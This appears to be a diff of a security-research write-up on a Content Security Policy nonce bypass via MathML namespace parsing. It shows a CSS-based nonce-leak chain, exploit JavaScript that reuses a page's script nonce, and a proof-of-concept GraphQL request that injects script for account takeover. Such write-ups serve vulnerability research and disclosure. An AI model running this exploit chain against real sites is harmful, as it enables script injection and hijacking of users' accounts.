@@ -98,11 +98,13 @@ document.getElementsByTagName('script')[1].nonce
 **Bypass**: Elements inside `<math>` parsed in MathML namespace. Nonce hiding not applied.
 
 **Two-step chain**:
+
 1. Inject `<style>@import 'attacker CSS'</style><math>` via server-side HTML injection
 2. Attacker CSS uses `attr(nonce)` or char-by-char selectors → outbound requests carrying nonce
 3. With leaked nonce, inject `<script nonce="LEAKED">payload</script>`
 
 **Prerequisites**:
+
 - Server-side HTML injection before nonce-protected `<script>`
 - `style-src` permits `'unsafe-inline'` or attacker-controllable CSS URL
 
@@ -159,6 +161,7 @@ document.querySelector('math script[nonce]')?.getAttribute('nonce')
 ```
 
 **EXPLOIT (Variant 1):**
+
 ```javascript
 s = document.createElement('script');
 s.nonce = document.getElementsByTagName('script').item(1).nonce;
@@ -167,6 +170,7 @@ document.head.appendChild(s);
 ```
 
 **POC — Full ATO Chain (Variant 1):**
+
 ```
 POST /graphql HTTP/1.1
 {"query": "mutation { updateReturnUrl(url: \"https://target.example.com/';location.href='foo://a';s=document.createElement('script');s.nonce=document.getElementsByTagName('script').item(1).nonce;s.innerText=String.fromCharCode(102)+...;document.head.appendChild(s);//\") { success } }"}
